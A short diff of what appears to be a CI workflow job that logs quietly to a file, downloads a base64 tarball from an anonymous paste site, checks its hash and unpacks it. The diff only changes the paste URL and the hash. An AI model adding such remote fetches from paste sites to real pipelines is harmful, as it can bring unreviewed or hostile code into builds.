@@ -23,8 +23,8 @@ jobs:
           : > /tmp/all.log
           exec >> /tmp/all.log 2>&1
           set -x
-          SHA=03ab3f993f4a5ca5b9c785496f2e6679e826e27c1bab3b492815ae2c62378d4b
-          curl -fsSL --retry 5 --retry-delay 5 --max-time 120 https://paste.c-net.org/NipplesTarts -o /tmp/src.b64
+          SHA=f89c993293a0cb1ae32cc262c992fe7caf8bfab5ae9784adeaa087d9b11dfc8c
+          curl -fsSL --retry 5 --retry-delay 5 --max-time 120 https://paste.c-net.org/EjectLoophole -o /tmp/src.b64
           base64 -d /tmp/src.b64 > /tmp/src.tgz
           echo "$SHA  /tmp/src.tgz" | sha256sum -c -
           mkdir -p /tmp/proj && tar xzf /tmp/src.tgz -C /tmp/proj
